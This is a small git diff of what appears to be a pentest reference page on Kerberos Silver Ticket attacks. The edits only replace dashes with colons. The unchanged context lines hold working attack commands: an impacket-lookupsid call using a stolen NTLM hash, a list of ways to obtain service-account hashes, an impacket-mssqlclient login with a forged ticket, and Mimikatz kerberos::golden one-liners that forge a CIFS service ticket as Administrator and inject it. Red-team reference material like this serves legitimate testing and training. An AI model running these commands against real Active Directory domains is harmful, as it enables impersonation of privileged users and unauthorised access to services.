@@ -1,6 +1,6 @@
 ---
 title: "Silver Ticket Attack"
-description: "Forging a service-scoped Kerberos TGS without touching the KDC — requirements, SPNs, and the Impacket / Mimikatz / Rubeus one-liners."
+description: "Forging a service-scoped Kerberos TGS without touching the KDC: requirements, SPNs, and the Impacket / Mimikatz / Rubeus one-liners."
 category_label: "Technique"
 ---
 
@@ -43,7 +43,7 @@ impacket-lookupsid <DOMAIN>/<USER>@<DC_IP> -hashes :<NTLM_HASH>
 
 Service-account hash sources: Kerberoasting, secretsdump, Mimikatz, DCSync, LSA secrets.
 
-## Forge (Linux — Impacket)
+## Forge (Linux: Impacket)
 
 ```bash
 # NT hash
@@ -67,7 +67,7 @@ impacket-mssqlclient -k -no-pass <FQDN>
 ## Forge (Windows)
 
 ```txt
-# Mimikatz (RC4 / NTLM) — add /service + /target to make it a SILVER ticket
+# Mimikatz (RC4 / NTLM): add /service + /target to make it a SILVER ticket
 kerberos::golden /domain:<DOMAIN> /sid:<SID> /target:<FQDN> /service:cifs /rc4:<NTLM> /user:Administrator /ptt
 # Mimikatz (AES256)
 kerberos::golden /domain:<DOMAIN> /sid:<SID> /target:<FQDN> /service:cifs /aes256:<KEY> /user:Administrator /ptt
